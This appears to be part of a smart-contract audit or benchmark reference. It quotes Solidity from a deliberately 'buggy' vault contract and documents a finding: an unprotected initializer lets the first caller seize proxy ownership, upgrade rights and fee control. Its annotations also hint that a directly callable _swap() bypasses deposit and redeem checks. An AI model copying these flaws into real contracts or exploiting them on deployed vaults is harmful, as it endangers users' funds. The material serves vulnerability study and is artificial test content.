+<p>E-_initialize · source：<a href="../buggy/MainContractFlattened.sol">冻结材料 3885–3894</a></p><pre><code>  function _initialize(
+    string memory name_,
+    string memory symbol_
+  ) public onlyInitializing {
+    ERC20Upgradeable.__ERC20_init(name_, symbol_);
+    OwnableUpgradeable.__Ownable_init();
+    ReentrancyGuardUpgradeable.__ReentrancyGuard_init();
+    UUPSUpgradeable.__UUPSUpgradeable_init();
+    PausableUpgradeable.__Pausable_init();
+  }</code></pre>
+<p>E-__Ownable_init_unchained · source：<a href="../buggy/MainContractFlattened.sol">冻结材料 1272–1274</a></p><pre><code>    function __Ownable_init_unchained() internal onlyInitializing {
+        _transferOwnership(_msgSender());
+    }</code></pre>
+<p>E-initializer · source：<a href="../buggy/MainContractFlattened.sol">冻结材料 1149–1164</a></p><pre><code>    modifier initializer() {
+        bool isTopLevelCall = !_initializing;
+        require(
+            (isTopLevelCall &amp;&amp; _initialized &lt; 1) || (!AddressUpgradeable.isContract(address(this)) &amp;&amp; _initialized == 1),
+            &quot;Initializable: contract is already initialized&quot;
+        );
+        _initialized = 1;
+        if (isTopLevelCall) {
+            _initializing = true;
+        }
+        _;
+        if (isTopLevelCall) {
+            _initializing = false;
+            emit Initialized(1);
+        }
+    }</code></pre>
+<p>E-_authorizeUpgrade · source：<a href="../buggy/MainContractFlattened.sol">冻结材料 3897–3897</a></p><pre><code>  function _authorizeUpgrade(address) internal override onlyOwner {}</code></pre>
+<p>E-setVaultAllocations · source：<a href="../buggy/MainContractFlattened.sol">冻结材料 3970–3979</a></p><pre><code>  function setVaultAllocations(
+    PortfolioAllocationOfSingleCategory[] calldata portfolioAllocation_
+  ) external onlyOwner {
+    for (uint256 i = 0; i &lt; portfolioAllocation_.length; i++) {
+      portfolioAllocation[
+        portfolioAllocation_[i].protocol
+      ] = portfolioAllocation_[i].percentage;
+    }
+  }
+</code></pre>
+<p>E-_diversify · source：<a href="../buggy/MainContractFlattened.sol">冻结材料 4207–4239</a></p><pre><code>  function _diversify(
+    DepositData calldata depositData,
+    address addressOfTokenForDiversification,
+    uint256 amountOfTokenForDiversification
+  ) internal returns (uint256) {
+    uint256 portfolioSharesToBeMinted = 0;
+    for (uint256 idx = 0; idx &lt; vaults.length; idx++) {
+      // slither-disable-next-line calls-loop
+      string memory nameOfThisVault = vaults[idx].name();
+      uint256 zapInAmountForThisVault = Math.mulDiv(
+        amountOfTokenForDiversification,
+        portfolioAllocation[nameOfThisVault],
+        100
+      );
+      // slither-disable-next-line incorrect-equality
+      if (zapInAmountForThisVault == 0) {
+        continue;
+      }
+      SafeERC20.forceApprove(
+        IERC20(addressOfTokenForDiversification),
+        address(vaults[idx]),
+        zapInAmountForThisVault
+      );
+
+      // slither-disable-next-line calls-loop
+      portfolioSharesToBeMinted = vaults[idx].deposit(
+        zapInAmountForThisVault,
+        depositData
+      );
+      require(portfolioSharesToBeMinted &gt; 0, &quot;Zap-In failed&quot;);
+    }
+    return portfolioSharesToBeMinted;
+  }</code></pre>
+</details>
+<h3>AC-INIT-APOLLO-VAULT-01</h3>
+<p>采用该版本的 ApolloXBscVault 底层业务代理若在自身存储尚未初始化时已可被外部调用，公开 initialize(...) 仅检查初始化状态。普通首次调用者可选定底层资产、名称、符号及费率配置，经 AbstractVaultV2._initialize 取得该代理的 owner 身份，并关闭项目方通过同一入口配置的机会。该 owner 可行使底层金库的组件地址、费率与实现管理权限。实现本体构造时锁定初始化。历史底层代理绑定和部署窗口未知。</p>
+<p>核验状态：human_reviewed；核验者：user。</p>
+<p>inference / validity：对共享底层金库而言，首次选定资产与管理者涉及业务代理的共享权限和资产规则，应由该业务组件的预期配置方决定。</p>
+<p>unknown / exploitability：上层 StableCoinVault 的源码类型引用表明预期组合关系。正式使用的底层实例地址、所绑定实现和首次初始化交易顺序仍未核实。若底层业务代理在创建交易内完成初始化，则交易间抢先窗口已关闭。</p>
+<details><summary>位置与证据</summary>
+<p>context：<a href="../buggy/MainContractFlattened.sol#L1139">buggy/MainContractFlattened.sol:1139–1154</a> initializer</p>
+<p>context：<a href="../buggy/MainContractFlattened.sol#L1268">buggy/MainContractFlattened.sol:1268–1274</a> __Ownable_init_unchained()</p>
+<p>context：<a href="../buggy/MainContractFlattened.sol#L3391">buggy/MainContractFlattened.sol:3391–3394</a> constructor()</p>
+<p>context：<a href="../buggy/MainContractFlattened.sol#L3396">buggy/MainContractFlattened.sol:3396–3407</a> _initialize(IERC20MetadataUpgradeable,string,string)</p>
+<p>affected_operation：<a href="../buggy/MainContractFlattened.sol#L3409">buggy/MainContractFlattened.sol:3409–3411</a> _authorizeUpgrade(address)</p>
+<p>root_cause：<a href="../buggy/MainContractFlattened.sol#L3569">buggy/MainContractFlattened.sol:3569–3582</a> initialize(IERC20MetadataUpgradeable,string,string,uint256,uint256)</p>
+<p>affected_operation：<a href="../buggy/MainContractFlattened.sol#L3584">buggy/MainContractFlattened.sol:3584–3587</a> updateApolloXAddr(address)</p>
+<p>affected_operation：<a href="../buggy/MainContractFlattened.sol#L3594">buggy/MainContractFlattened.sol:3594–3605</a> updatePerformanceFeeMetaData(uint256,uint256)</p>
+<p>context：<a href="../buggy/MainContractFlattened.sol#L4474">buggy/MainContractFlattened.sol:4474–4487</a> initialize(string,string,address)</p>
+<p>E-guard · source：<a href="../buggy/MainContractFlattened.sol">冻结材料 1139–1154</a></p><pre><code>
+    /**
+     * @dev Triggered when the contract has been initialized or reinitialized.
+     */
+    event Initialized(uint8 version);
+
+    /**
+     * @dev A modifier that defines a protected initializer function that can be invoked at most once. In its scope,
+     * `onlyInitializing` functions can be used to initialize parent contracts. Equivalent to `reinitializer(1)`.
+     */
+    modifier initializer() {
+        bool isTopLevelCall = !_initializing;
+        require(
+            (isTopLevelCall &amp;&amp; _initialized &lt; 1) || (!AddressUpgradeable.isContract(address(this)) &amp;&amp; _initialized == 1),
+            &quot;Initializable: contract is already initialized&quot;
+        );</code></pre>
+<p>E-owner · source：<a href="../buggy/MainContractFlattened.sol">冻结材料 1268–1274</a></p><pre><code>    function __Ownable_init() internal onlyInitializing {
+        __Ownable_init_unchained();
+    }
+
+    function __Ownable_init_unchained() internal onlyInitializing {
+        _transferOwnership(_msgSender());
+    }</code></pre>
+<p>E-impl-lock · source：<a href="../buggy/MainContractFlattened.sol">冻结材料 3391–3394</a></p><pre><code>  /// @custom:oz-upgrades-unsafe-allow constructor
+  constructor() {
+    _disableInitializers();
+  }</code></pre>
+<p>E-vault-initialize · source：<a href="../buggy/MainContractFlattened.sol">冻结材料 3396–3407</a></p><pre><code>  function _initialize(
+    IERC20MetadataUpgradeable asset_,
+    string memory name_,
+    string memory symbol_
+  ) public onlyInitializing {
+    ERC4626Upgradeable.__ERC4626_init(asset_);
+    ERC20Upgradeable.__ERC20_init(name_, symbol_);
+    OwnableUpgradeable.__Ownable_init();
+    ReentrancyGuardUpgradeable.__ReentrancyGuard_init();
+    UUPSUpgradeable.__UUPSUpgradeable_init();
+    PausableUpgradeable.__Pausable_init();
+  }</code></pre>
+<p>E-upgrade-role · source：<a href="../buggy/MainContractFlattened.sol">冻结材料 3409–3411</a></p><pre><code>  // solhint-disable-next-line no-empty-blocks
+  function _authorizeUpgrade(address) internal override onlyOwner {}
+</code></pre>
+<p>E-apollo-init · source：<a href="../buggy/MainContractFlattened.sol">冻结材料 3569–3582</a></p><pre><code>  function initialize(
+    IERC20MetadataUpgradeable asset_,
+    string memory name_,
+    string memory symbol_,
+    uint256 ratioAfterPerformanceFee_,
+    uint256 denominator_
+  ) public initializer {
+    AbstractVaultV2._initialize(asset_, name_, symbol_);
+
+    apolloX = IApolloX(0x1b6F2d3844C6ae7D56ceb3C3643b9060ba28FEb0);
+    ALP = IERC20(0x4E47057f45adF24ba41375a175dA0357cB3480E5);
+    ratioAfterPerformanceFee = ratioAfterPerformanceFee_;
+    denominator = denominator_;
+  }</code></pre>
+<p>E-apollo-role · source：<a href="../buggy/MainContractFlattened.sol">冻结材料 3584–3587</a></p><pre><code>  function updateApolloXAddr(address newAddr) public onlyOwner {
+    require(newAddr != address(0), &quot;Address cannot be zero&quot;);
+    apolloX = IApolloX(newAddr);
+  }</code></pre>
+<p>E-fee-role · source：<a href="../buggy/MainContractFlattened.sol">冻结材料 3594–3605</a></p><pre><code>  function updatePerformanceFeeMetaData(
+    uint256 ratioAfterPerformanceFee_,
+    uint256 denominator_
+  ) public onlyOwner {
+    require(denominator_ != 0, &quot;denominator cannot be zero&quot;);
+    require(
+      ratioAfterPerformanceFee_ &lt;= denominator_,
+      &quot;ratioAfterPerformanceFee_ cannot be greater than denominator_&quot;
+    );
+    ratioAfterPerformanceFee = ratioAfterPerformanceFee_;
+    denominator = denominator_;
+  }</code></pre>
+<p>E-stablecoin-reference · source：<a href="../buggy/MainContractFlattened.sol">冻结材料 4474–4487</a></p><pre><code>  function initialize(
+    string memory name_,
+    string memory symbol_,
+    address apolloXBscVaultAddr
+  ) public initializer {
+    BasePortfolioV2._initialize(name_, symbol_);
+
+    require(
+      apolloXBscVaultAddr != address(0),
+      &quot;apolloXBscVaultAddr cannot be zero&quot;
+    );
+
+    vaults = [AbstractVaultV2(ApolloXBscVault(apolloXBscVaultAddr))];
+  }</code></pre>
+</details>
+</section>
+<!-- evaluation-reference:end -->
+</article>
+<article id="snippet-1" data-record-type="snippet" data-snippet-index="1" data-source-file="contracts/BasePortfolioV2.sol" data-start="226" data-end="241" data-legacy-json="{&quot;file&quot;:&quot;contracts/BasePortfolioV2.sol&quot;,&quot;contract&quot;:&quot;正常存款入口 · 完整业务操作&quot;,&quot;start&quot;:226,&quot;end&quot;:241,&quot;notes&quot;:[{&quot;from&quot;:228,&quot;contains&quot;:&quot;) public updateRewards whenNotPaused nonReentrant&quot;,&quot;title&quot;:&quot;存款入口承担完整流程&quot;,&quot;text&quot;:&quot;先更新奖励并执行暂停／重入保护，随后收款、投入下游金库并铸造对应份额。&quot;},{&quot;from&quot;:235,&quot;contains&quot;:&quot;) = _getToken(depositData);&quot;,&quot;title&quot;:&quot;经收款辅助函数进入兑换&quot;,&quot;text&quot;:&quot;_getToken() 会先从当前调用者转入 depositData.amount，再决定是否调用 _swap()。&quot;},{&quot;from&quot;:241,&quot;contains&quot;:&quot;_mintShares(depositData, portfolioSharesToBeMinted)&quot;,&quot;title&quot;:&quot;与份额登记配套&quot;,&quot;text&quot;:&quot;存款兑换属于收款、投入和铸造份额组成的完整流程。&quot;}]}"><h3>contracts/BasePortfolioV2.sol:226-241</h3>
+<a href="../buggy/BasePortfolioV2.sol#L226">打开登记源码行 226–241</a>
+<span class="source-line" id="snippet-1-L226"><span class="line-no">226</span>  function deposit(</span>
+<span class="source-line" id="snippet-1-L227"><span class="line-no">227</span>    DepositData calldata depositData</span>
+<span class="source-line" id="snippet-1-L228"><span class="line-no">228</span>  ) public updateRewards whenNotPaused nonReentrant {</span>
+<span class="source-line" id="snippet-1-L229"><span class="line-no">229</span>    require(depositData.amount &gt; 0, &quot;amount must &gt; 0&quot;);</span>
+<span class="source-line" id="snippet-1-L230"><span class="line-no">230</span></span>
+<span class="source-line" id="snippet-1-L231"><span class="line-no">231</span>    // Transfer tokens from the user to the contract</span>
+<span class="source-line" id="snippet-1-L232"><span class="line-no">232</span>    (</span>
+<span class="source-line" id="snippet-1-L233"><span class="line-no">233</span>      address addressOfTokenForDiversification,</span>
+<span class="source-line" id="snippet-1-L234"><span class="line-no">234</span>      uint256 amountOfTokenForDiversification</span>
+<span class="source-line" id="snippet-1-L235"><span class="line-no">235</span>    ) = _getToken(depositData);</span>
+<span class="source-line" id="snippet-1-L236"><span class="line-no">236</span>    uint256 portfolioSharesToBeMinted = _diversify(</span>
+<span class="source-line" id="snippet-1-L237"><span class="line-no">237</span>      depositData,</span>
+<span class="source-line" id="snippet-1-L238"><span class="line-no">238</span>      addressOfTokenForDiversification,</span>
+<span class="source-line" id="snippet-1-L239"><span class="line-no">239</span>      amountOfTokenForDiversification</span>
+<span class="source-line" id="snippet-1-L240"><span class="line-no">240</span>    );</span>
+<span class="source-line" id="snippet-1-L241"><span class="line-no">241</span>    _mintShares(depositData, portfolioSharesToBeMinted);</span>
+<aside data-record-type="snippet-note" data-from="228" data-to="None" data-contains=") public updateRewards whenNotPaused nonReentrant" data-legacy-json="{&quot;from&quot;:228,&quot;contains&quot;:&quot;) public updateRewards whenNotPaused nonReentrant&quot;,&quot;title&quot;:&quot;存款入口承担完整流程&quot;,&quot;text&quot;:&quot;先更新奖励并执行暂停／重入保护，随后收款、投入下游金库并铸造对应份额。&quot;}"><a href="#snippet-1-L228">行 228–228</a> <strong>存款入口承担完整流程</strong><p>先更新奖励并执行暂停／重入保护，随后收款、投入下游金库并铸造对应份额。</p></aside>
+<aside data-record-type="snippet-note" data-from="235" data-to="None" data-contains=") = _getToken(depositData);" data-legacy-json="{&quot;from&quot;:235,&quot;contains&quot;:&quot;) = _getToken(depositData);&quot;,&quot;title&quot;:&quot;经收款辅助函数进入兑换&quot;,&quot;text&quot;:&quot;_getToken() 会先从当前调用者转入 depositData.amount，再决定是否调用 _swap()。&quot;}"><a href="#snippet-1-L235">行 235–235</a> <strong>经收款辅助函数进入兑换</strong><p>_getToken() 会先从当前调用者转入 depositData.amount，再决定是否调用 _swap()。</p></aside>
+<aside data-record-type="snippet-note" data-from="241" data-to="None" data-contains="_mintShares(depositData, portfolioSharesToBeMinted)" data-legacy-json="{&quot;from&quot;:241,&quot;contains&quot;:&quot;_mintShares(depositData, portfolioSharesToBeMinted)&quot;,&quot;title&quot;:&quot;与份额登记配套&quot;,&quot;text&quot;:&quot;存款兑换属于收款、投入和铸造份额组成的完整流程。&quot;}"><a href="#snippet-1-L241">行 241–241</a> <strong>与份额登记配套</strong><p>存款兑换属于收款、投入和铸造份额组成的完整流程。</p></aside>
+</article>
+<article id="snippet-2" data-record-type="snippet" data-snippet-index="2" data-source-file="contracts/BasePortfolioV2.sol" data-start="384" data-end="400" data-legacy-json="{&quot;file&quot;:&quot;contracts/BasePortfolioV2.sol&quot;,&quot;contract&quot;:&quot;存款子路径 · 先收款后兑换&quot;,&quot;start&quot;:384,&quot;end&quot;:400,&quot;notes&quot;:[{&quot;from&quot;:387,&quot;contains&quot;:&quot;SafeERC20.safeTransferFrom&quot;,&quot;title&quot;:&quot;先收取调用者资金&quot;,&quot;text&quot;:&quot;从 msg.sender 向本合约转入 depositData.amount；直接调用 _swap() 不会执行该步骤。&quot;,&quot;to&quot;:392},{&quot;from&quot;:393,&quot;contains&quot;:&quot;depositData.aggregatorData.length &gt; 0&quot;,&quot;title&quot;:&quot;按需进入兑换子步骤&quot;,&quot;text&quot;:&quot;只有聚合器数据非空才调用 _swap(tokenIn, aggregatorData)，随后由存款入口继续投入及份额登记。&quot;,&quot;to&quot;:396}]}"><h3>contracts/BasePortfolioV2.sol:384-400</h3>
+<a href="../buggy/BasePortfolioV2.sol#L384">打开登记源码行 384–400</a>
+<span class="source-line" id="snippet-2-L384"><span class="line-no">384</span>  function _getToken(</span>
+<span class="source-line" id="snippet-2-L385"><span class="line-no">385</span>    DepositData calldata depositData</span>
+<span class="source-line" id="snippet-2-L386"><span class="line-no">386</span>  ) internal returns (address, uint256) {</span>
+<span class="source-line" id="snippet-2-L387"><span class="line-no">387</span>    SafeERC20.safeTransferFrom(</span>
+<span class="source-line" id="snippet-2-L388"><span class="line-no">388</span>      IERC20(depositData.tokenIn),</span>
+<span class="source-line" id="snippet-2-L389"><span class="line-no">389</span>      msg.sender,</span>
+<span class="source-line" id="snippet-2-L390"><span class="line-no">390</span>      address(this),</span>
+<span class="source-line" id="snippet-2-L391"><span class="line-no">391</span>      depositData.amount</span>
+<span class="source-line" id="snippet-2-L392"><span class="line-no">392</span>    );</span>
+<span class="source-line" id="snippet-2-L393"><span class="line-no">393</span>    if (depositData.aggregatorData.length &gt; 0) {</span>
+<span class="source-line" id="snippet-2-L394"><span class="line-no">394</span>      return (</span>
+<span class="source-line" id="snippet-2-L395"><span class="line-no">395</span>        depositData.tokenInAfterSwap,</span>
+<span class="source-line" id="snippet-2-L396"><span class="line-no">396</span>        _swap(IERC20(depositData.tokenIn), depositData.aggregatorData)</span>
+<span class="source-line" id="snippet-2-L397"><span class="line-no">397</span>      );</span>
+<span class="source-line" id="snippet-2-L398"><span class="line-no">398</span>    }</span>
+<span class="source-line" id="snippet-2-L399"><span class="line-no">399</span>    return (depositData.tokenIn, depositData.amount);</span>
+<span class="source-line" id="snippet-2-L400"><span class="line-no">400</span>  }</span>
+<aside data-record-type="snippet-note" data-from="387" data-to="392" data-contains="SafeERC20.safeTransferFrom" data-legacy-json="{&quot;from&quot;:387,&quot;contains&quot;:&quot;SafeERC20.safeTransferFrom&quot;,&quot;title&quot;:&quot;先收取调用者资金&quot;,&quot;text&quot;:&quot;从 msg.sender 向本合约转入 depositData.amount；直接调用 _swap() 不会执行该步骤。&quot;,&quot;to&quot;:392}"><a href="#snippet-2-L387">行 387–392</a> <strong>先收取调用者资金</strong><p>从 msg.sender 向本合约转入 depositData.amount；直接调用 _swap() 不会执行该步骤。</p></aside>
+<aside data-record-type="snippet-note" data-from="393" data-to="396" data-contains="depositData.aggregatorData.length &gt; 0" data-legacy-json="{&quot;from&quot;:393,&quot;contains&quot;:&quot;depositData.aggregatorData.length &gt; 0&quot;,&quot;title&quot;:&quot;按需进入兑换子步骤&quot;,&quot;text&quot;:&quot;只有聚合器数据非空才调用 _swap(tokenIn, aggregatorData)，随后由存款入口继续投入及份额登记。&quot;,&quot;to&quot;:396}"><a href="#snippet-2-L393">行 393–396</a> <strong>按需进入兑换子步骤</strong><p>只有聚合器数据非空才调用 _swap(tokenIn, aggregatorData)，随后由存款入口继续投入及份额登记。</p></aside>
+</article>
+<article id="snippet-3" data-record-type="snippet" data-snippet-index="3" data-source-file="contracts/BasePortfolioV2.sol" data-start="244" data-end="271" data-legacy-json="{&quot;file&quot;:&quot;contracts/BasePortfolioV2.sol&quot;,&quot;contract&quot;:&quot;正常赎回入口 · 资产与份额核销&quot;,&quot;start&quot;:244,&quot;end&quot;:271,&quot;notes&quot;:[{&quot;from&quot;:249,&quot;contains&quot;:&quot;uint256 vaultShares = Math.mulDiv&quot;,&quot;title&quot;:&quot;按本次赎回份额计算资产&quot;,&quot;text&quot;:&quot;依据 redeemData.amount 和总份额计算要从下游金库赎回的数量。&quot;,&quot;to&quot;:253},{&quot;from&quot;:260,&quot;contains&quot;:&quot;) = vaults[i].redeem(vaultShares, redeemData);&quot;,&quot;title&quot;:&quot;先取得赎回所得&quot;,&quot;text&quot;:&quot;下游赎回后，再通过 _returnRedeemInDesiredTokenToUser() 决定是否兑换并转给接收者。&quot;,&quot;to&quot;:267},{&quot;from&quot;:270,&quot;contains&quot;:&quot;_burn(msg.sender, redeemData.amount)&quot;,&quot;title&quot;:&quot;销毁当前调用者的份额&quot;,&quot;text&quot;:&quot;金库赎回与用户份额销毁处于同一笔交易；份额不足导致回滚。直接 _swap() 绕过这段核销。&quot;}]}"><h3>contracts/BasePortfolioV2.sol:244-271</h3>
+<a href="../buggy/BasePortfolioV2.sol#L244">打开登记源码行 244–271</a>
+<span class="source-line" id="snippet-3-L244"><span class="line-no">244</span>  function redeem(</span>
+<span class="source-line" id="snippet-3-L245"><span class="line-no">245</span>    RedeemData calldata redeemData</span>
+<span class="source-line" id="snippet-3-L246"><span class="line-no">246</span>  ) public updateRewards whenNotPaused nonReentrant {</span>
+<span class="source-line" id="snippet-3-L247"><span class="line-no">247</span>    require(redeemData.amount &lt;= totalSupply(), &quot;Shares exceed total supply&quot;);</span>
+<span class="source-line" id="snippet-3-L248"><span class="line-no">248</span>    for (uint256 i = 0; i &lt; vaults.length; i++) {</span>
+<span class="source-line" id="snippet-3-L249"><span class="line-no">249</span>      uint256 vaultShares = Math.mulDiv(</span>
+<span class="source-line" id="snippet-3-L250"><span class="line-no">250</span>        vaults[i].balanceOf(address(this)),</span>
+<span class="source-line" id="snippet-3-L251"><span class="line-no">251</span>        redeemData.amount,</span>
+<span class="source-line" id="snippet-3-L252"><span class="line-no">252</span>        totalSupply()</span>
+<span class="source-line" id="snippet-3-L253"><span class="line-no">253</span>      );</span>
+<span class="source-line" id="snippet-3-L254"><span class="line-no">254</span>      if (vaultShares &gt; 0) {</span>
+<span class="source-line" id="snippet-3-L255"><span class="line-no">255</span>        (</span>
+<span class="source-line" id="snippet-3-L256"><span class="line-no">256</span>          uint256 redeemAmount,</span>
+<span class="source-line" id="snippet-3-L257"><span class="line-no">257</span>          address tokenOutFromRedeem,</span>
+<span class="source-line" id="snippet-3-L258"><span class="line-no">258</span>          address desiredTokenOut,</span>
+<span class="source-line" id="snippet-3-L259"><span class="line-no">259</span>          bytes memory aggregatorData</span>
+<span class="source-line" id="snippet-3-L260"><span class="line-no">260</span>        ) = vaults[i].redeem(vaultShares, redeemData);</span>
+<span class="source-line" id="snippet-3-L261"><span class="line-no">261</span>        _returnRedeemInDesiredTokenToUser(</span>
+<span class="source-line" id="snippet-3-L262"><span class="line-no">262</span>          redeemData.receiver,</span>
+<span class="source-line" id="snippet-3-L263"><span class="line-no">263</span>          redeemAmount,</span>
+<span class="source-line" id="snippet-3-L264"><span class="line-no">264</span>          tokenOutFromRedeem,</span>
+<span class="source-line" id="snippet-3-L265"><span class="line-no">265</span>          desiredTokenOut,</span>
+<span class="source-line" id="snippet-3-L266"><span class="line-no">266</span>          aggregatorData</span>
+<span class="source-line" id="snippet-3-L267"><span class="line-no">267</span>        );</span>
+<span class="source-line" id="snippet-3-L268"><span class="line-no">268</span>      }</span>
+<span class="source-line" id="snippet-3-L269"><span class="line-no">269</span>    }</span>
+<span class="source-line" id="snippet-3-L270"><span class="line-no">270</span>    _burn(msg.sender, redeemData.amount);</span>
+<span class="source-line" id="snippet-3-L271"><span class="line-no">271</span>  }</span>
+<aside data-record-type="snippet-note" data-from="249" data-to="253" data-contains="uint256 vaultShares = Math.mulDiv" data-legacy-json="{&quot;from&quot;:249,&quot;contains&quot;:&quot;uint256 vaultShares = Math.mulDiv&quot;,&quot;title&quot;:&quot;按本次赎回份额计算资产&quot;,&quot;text&quot;:&quot;依据 redeemData.amount 和总份额计算要从下游金库赎回的数量。&quot;,&quot;to&quot;:253}"><a href="#snippet-3-L249">行 249–253</a> <strong>按本次赎回份额计算资产</strong><p>依据 redeemData.amount 和总份额计算要从下游金库赎回的数量。</p></aside>
+<aside data-record-type="snippet-note" data-from="260" data-to="267" data-contains=") = vaults[i].redeem(vaultShares, redeemData);" data-legacy-json="{&quot;from&quot;:260,&quot;contains&quot;:&quot;) = vaults[i].redeem(vaultShares, redeemData);&quot;,&quot;title&quot;:&quot;先取得赎回所得&quot;,&quot;text&quot;:&quot;下游赎回后，再通过 _returnRedeemInDesiredTokenToUser() 决定是否兑换并转给接收者。&quot;,&quot;to&quot;:267}"><a href="#snippet-3-L260">行 260–267</a> <strong>先取得赎回所得</strong><p>下游赎回后，再通过 _returnRedeemInDesiredTokenToUser() 决定是否兑换并转给接收者。</p></aside>
+<aside data-record-type="snippet-note" data-from="270" data-to="None" data-contains="_burn(msg.sender, redeemData.amount)" data-legacy-json="{&quot;from&quot;:270,&quot;contains&quot;:&quot;_burn(msg.sender, redeemData.amount)&quot;,&quot;title&quot;:&quot;销毁当前调用者的份额&quot;,&quot;text&quot;:&quot;金库赎回与用户份额销毁处于同一笔交易；份额不足导致回滚。直接 _swap() 绕过这段核销。&quot;}"><a href="#snippet-3-L270">行 270–270</a> <strong>销毁当前调用者的份额</strong><p>金库赎回与用户份额销毁处于同一笔交易；份额不足导致回滚。直接 _swap() 绕过这段核销。</p></aside>
+</article>
+<article id="snippet-4" data-record-type="snippet" data-snippet-index="4" data-source-file="contracts/BasePortfolioV2.sol" data-start="449" data-end="466" data-legacy-json="{&quot;file&quot;:&quot;contracts/BasePortfolioV2.sol&quot;,&quot;contract&quot;:&quot;赎回子路径 · 按需兑换所得资产&quot;,&quot;start&quot;:449,&quot;end&quot;:466,&quot;notes&quot;:[{&quot;from&quot;:456,&quot;contains&quot;:&quot;aggregatorData.length &gt; 0&quot;,&quot;title&quot;:&quot;兑换服务于赎回流程&quot;,&quot;text&quot;:&quot;存在聚合器数据时调用 _swap(tokenOutFromRedeem, aggregatorData)，否则直接转出 redeemAmount。&quot;,&quot;to&quot;:457},{&quot;from&quot;:458,&quot;contains&quot;:&quot;SafeERC20.safeTransfer&quot;,&quot;title&quot;:&quot;兑换之后继续交付资产&quot;,&quot;text&quot;:&quot;返回正常赎回流程交付期望代币，最终由外层销毁调用者份额。&quot;}]}"><h3>contracts/BasePortfolioV2.sol:449-466</h3>
+<a href="../buggy/BasePortfolioV2.sol#L449">打开登记源码行 449–466</a>
+<span class="source-line" id="snippet-4-L449"><span class="line-no">449</span>  function _returnRedeemInDesiredTokenToUser(</span>
+<span class="source-line" id="snippet-4-L450"><span class="line-no">450</span>    address receiver,</span>
+<span class="source-line" id="snippet-4-L451"><span class="line-no">451</span>    uint256 redeemAmount,</span>
+<span class="source-line" id="snippet-4-L452"><span class="line-no">452</span>    address tokenOutFromRedeem,</span>
+<span class="source-line" id="snippet-4-L453"><span class="line-no">453</span>    address desiredTokenOut,</span>
+<span class="source-line" id="snippet-4-L454"><span class="line-no">454</span>    bytes memory aggregatorData</span>
+<span class="source-line" id="snippet-4-L455"><span class="line-no">455</span>  ) internal {</span>
+<span class="source-line" id="snippet-4-L456"><span class="line-no">456</span>    if (aggregatorData.length &gt; 0) {</span>
+<span class="source-line" id="snippet-4-L457"><span class="line-no">457</span>      uint256 swappedAmount = _swap(IERC20(tokenOutFromRedeem), aggregatorData);</span>
+<span class="source-line" id="snippet-4-L458"><span class="line-no">458</span>      SafeERC20.safeTransfer(IERC20(desiredTokenOut), receiver, swappedAmount);</span>
+<span class="source-line" id="snippet-4-L459"><span class="line-no">459</span>    } else {</span>
+<span class="source-line" id="snippet-4-L460"><span class="line-no">460</span>      SafeERC20.safeTransfer(</span>
+<span class="source-line" id="snippet-4-L461"><span class="line-no">461</span>        IERC20(tokenOutFromRedeem),</span>
+<span class="source-line" id="snippet-4-L462"><span class="line-no">462</span>        receiver,</span>
+<span class="source-line" id="snippet-4-L463"><span class="line-no">463</span>        redeemAmount</span>
+<span class="source-line" id="snippet-4-L464"><span class="line-no">464</span>      );</span>
+<span class="source-line" id="snippet-4-L465"><span class="line-no">465</span>    }</span>
+<span class="source-line" id="snippet-4-L466"><span class="line-no">466</span>  }</span>
+<aside data-record-type="snippet-note" data-from="456" data-to="457" data-contains="aggregatorData.length &gt; 0" data-legacy-json="{&quot;from&quot;:456,&quot;contains&quot;:&quot;aggregatorData.length &gt; 0&quot;,&quot;title&quot;:&quot;兑换服务于赎回流程&quot;,&quot;text&quot;:&quot;存在聚合器数据时调用 _swap(tokenOutFromRedeem, aggregatorData)，否则直接转出 redeemAmount。&quot;,&quot;to&quot;:457}"><a href="#snippet-4-L456">行 456–457</a> <strong>兑换服务于赎回流程</strong><p>存在聚合器数据时调用 _swap(tokenOutFromRedeem, aggregatorData)，否则直接转出 redeemAmount。</p></aside>
+<aside data-record-type="snippet-note" data-from="458" data-to="None" data-contains="SafeERC20.safeTransfer" data-legacy-json="{&quot;from&quot;:458,&quot;contains&quot;:&quot;SafeERC20.safeTransfer&quot;,&quot;title&quot;:&quot;兑换之后继续交付资产&quot;,&quot;text&quot;:&quot;返回正常赎回流程交付期望代币，最终由外层销毁调用者份额。&quot;}"><a href="#snippet-4-L458">行 458–458</a> <strong>兑换之后继续交付资产</strong><p>返回正常赎回流程交付期望代币，最终由外层销毁调用者份额。</p></aside>
+</article>
+<article id="snippet-5" data-record-type="snippet" data-snippet-index="5" data-source-file="contracts/BasePortfolioV2.sol" data-start="273" data-end="310" data-legacy-json="{&quot;file&quot;:&quot;contracts/BasePortfolioV2.sol&quot;,&quot;contract&quot;:&quot;正常领奖入口 · 调用者份额与奖励路径&quot;,&quot;start&quot;:273,&quot;end&quot;:310,&quot;notes&quot;:[{&quot;from&quot;:278,&quot;contains&quot;:&quot;getClaimableRewards(payable(msg.sender))&quot;,&quot;title&quot;:&quot;以当前调用者查询权益&quot;,&quot;text&quot;:&quot;正常领奖入口先查询调用者可领取的奖励。&quot;},{&quot;from&quot;:279,&quot;contains&quot;:&quot;uint256 userShares = balanceOf(msg.sender)&quot;,&quot;title&quot;:&quot;检查调用者持有份额&quot;,&quot;text&quot;:&quot;无份额时返回；独立调用 _swap() 不会执行该判断。&quot;,&quot;to&quot;:282},{&quot;from&quot;:301,&quot;contains&quot;:&quot;_claimAllTheRewardsInThisVault&quot;,&quot;title&quot;:&quot;进入奖励处理流程&quot;,&quot;text&quot;:&quot;奖励领取经下游 claim、可选兑换及奖励记录更新完成。&quot;,&quot;to&quot;:308}]}"><h3>contracts/BasePortfolioV2.sol:273-310</h3>
+<a href="../buggy/BasePortfolioV2.sol#L273">打开登记源码行 273–310</a>
+<span class="source-line" id="snippet-5-L273"><span class="line-no">273</span>  function claim(</span>
+<span class="source-line" id="snippet-5-L274"><span class="line-no">274</span>    ClaimData memory claimData,</span>
+<span class="source-line" id="snippet-5-L275"><span class="line-no">275</span>    bool useDump</span>
+<span class="source-line" id="snippet-5-L276"><span class="line-no">276</span>  ) public whenNotPaused updateRewards {</span>
+<span class="source-line" id="snippet-5-L277"><span class="line-no">277</span>    ClaimableRewardOfAProtocol[]</span>
+<span class="source-line" id="snippet-5-L278"><span class="line-no">278</span>      memory totalClaimableRewards = getClaimableRewards(payable(msg.sender));</span>
+<span class="source-line" id="snippet-5-L279"><span class="line-no">279</span>    uint256 userShares = balanceOf(msg.sender);</span>
+<span class="source-line" id="snippet-5-L280"><span class="line-no">280</span>    // slither-disable-next-line incorrect-equality</span>
